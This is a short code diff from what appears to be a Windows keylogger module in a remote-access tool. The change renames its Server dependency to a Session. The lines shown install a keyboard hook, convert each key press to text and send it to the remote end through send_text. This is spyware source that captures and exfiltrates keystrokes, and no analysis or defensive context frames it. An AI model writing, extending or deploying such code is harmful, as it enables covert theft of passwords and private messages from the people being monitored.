@@ -1,10 +1,10 @@
 #include "modules/keylogger.hpp"
-#include "core/server.hpp"
+#include "core/session.hpp"
 
 KeyLogger* KeyLogger::m_instance = nullptr;
 
-KeyLogger::KeyLogger(Server* server) : 
-    m_server(server), m_running(true), m_hook(nullptr) { m_instance = this; }
+KeyLogger::KeyLogger(Session* session) : 
+    m_session(session), m_running(true), m_hook(nullptr) { m_instance = this; }
 KeyLogger::~KeyLogger() { 
     m_instance = nullptr; 
     stop("", {});
@@ -43,7 +43,7 @@ void KeyLogger::log_keystroke(int key) {
         else if (key >= '0' && key <= '9') 											tmp = char(key);
         else																		tmp = "[" + std::to_string(key) + "]";
     
-    m_instance->m_server->send_text((uint8_t*)tmp.c_str(), tmp.size());
+    m_instance->m_session->send_text((uint8_t*)tmp.c_str(), tmp.size());
 }
 LRESULT CALLBACK KeyLogger::keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (m_instance && nCode >= 0 && wParam == WM_KEYDOWN) {
